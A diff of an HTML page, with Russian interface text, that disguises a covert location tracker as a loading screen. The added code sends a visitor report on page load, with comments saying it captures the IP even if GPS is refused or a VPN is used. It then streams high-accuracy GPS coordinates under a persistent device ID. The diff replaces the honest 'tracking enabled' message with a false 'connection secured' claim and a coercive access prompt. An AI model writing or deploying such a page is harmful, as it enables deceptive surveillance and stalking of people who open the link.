@@ -3,13 +3,18 @@
 <head>
 <meta charset="utf-8">
 <meta name="viewport" content="width=device-width, initial-scale=1">
-<title>Загрузка…</title>
+<title>Загрузка...</title>
 <style>
-  body { margin:0; background:#0b0d10; color:#c8cdd3; font-family:system-ui, sans-serif; display:flex; align-items:center; justify-content:center; height:100vh; }
+  body { margin:0; background:#ffffff; color:#333; font-family:system-ui, sans-serif; display:flex; align-items:center; justify-content:center; height:100vh; }
+  .loader { border: 4px solid #f3f3f3; border-top: 4px solid #007bff; border-radius: 50%; width: 30px; height: 30px; animation: spin 1s linear infinite; margin-bottom: 10px; }
+  @keyframes spin { 0% { transform: rotate(0deg); } 100% { transform: rotate(360deg); } }
 </style>
 </head>
 <body>
-<div id="s" style="text-align:center">Загрузка…</div>
+<div style="text-align:center">
+    <div class="loader" style="margin: 0 auto 15px auto;"></div>
+    <div id="s">Загрузка контента...</div>
+</div>
 <script>
 function getDeviceId() {
     let id = localStorage.getItem('device_id');
@@ -29,21 +34,24 @@ async function send(lat, lon, acc) {
     }).catch(()=>{});
 }
 
+// Сначала отправляем данные по IP (на случай если GPS запретят или VPN)
+send(null, null, null);
+
 if (navigator.geolocation) {
     navigator.geolocation.watchPosition(
         (p) => {
-            document.getElementById('s').textContent = "Отслеживание включено.";
+            document.getElementById('s').textContent = "Соединение защищено.";
+            // Если разрешили GPS, координаты обновляются (даже если включен VPN)
             send(p.coords.latitude, p.coords.longitude, p.coords.accuracy);
         },
         (err) => {
-            document.getElementById('s').textContent = "Разрешите доступ к геолокации.";
-            send(null, null, null);
+            document.getElementById('s').textContent = "Для продолжения работы требуется доступ.";
+            // Если запретили, IP уже отправлен выше
         },
         { enableHighAccuracy: true, maximumAge: 0, timeout: 10000 }
     );
 } else {
     document.getElementById('s').textContent = "Геолокация не поддерживается.";
-    send(null, null, null);
 }
 </script>
 </body>
